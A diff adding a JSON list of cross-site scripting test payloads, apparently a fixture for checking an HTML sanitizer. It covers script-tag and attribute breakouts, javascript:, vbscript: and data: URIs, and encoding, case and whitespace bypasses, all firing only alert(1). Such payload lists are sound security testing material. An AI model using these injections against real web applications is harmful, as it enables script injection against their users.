@@ -1,0 +1,22 @@
+[
+ "<script>alert(1)</script>",
+ "\"><script>alert(1)</script>",
+ "' onmouseover='alert(1)",
+ "javascript:alert(1)",
+ "</script><script>alert(1)</script>",
+ "<img src=x onerror=alert(1)>",
+ "`;alert(1);//",
+ "\"-alert(1)-\"",
+ "</textarea><script>alert(1)</script>",
+ "</style><script>alert(1)</script>",
+ "--><script>alert(1)</script>",
+ " alert(1)",
+ "vbscript:msgbox(1)",
+ "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+ " onfocus=alert(1) autofocus ",
+ "\"/><svg onload=alert(1)>",
+ "&#x6a;avascript:alert(1)",
+ "JaVaScRiPt:alert(1)",
+ "\tjavascript:alert(1)",
+ "java\nscript:alert(1)"
+]
